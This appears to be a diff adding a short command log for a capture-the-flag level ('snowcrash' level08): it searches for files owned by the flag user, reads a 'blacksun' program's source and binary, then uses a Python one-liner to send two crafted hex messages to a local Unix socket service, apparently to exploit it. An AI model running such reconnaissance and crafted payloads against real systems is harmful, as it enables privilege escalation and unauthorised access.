@@ -1,0 +1,16 @@
+find / -user flag08 -type f 2>/dev/null
+id
+ls -l /opt/snowcrash/level08/
+less /opt/snowcrash/level08/blacksun.c
+less /opt/snowcrash/level08/blacksun
+
+python3 -c '
+import socket
+s = socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)
+s.connect("/run/blacksun/blacksun.sock")
+s.sendall(bytes.fromhex("0102000000720000adde"))
+print(s.recv(1024))
+s.sendall(bytes.fromhex("4102000000720000adde"))
+print(s.recv(1024))
+s.close()
+'
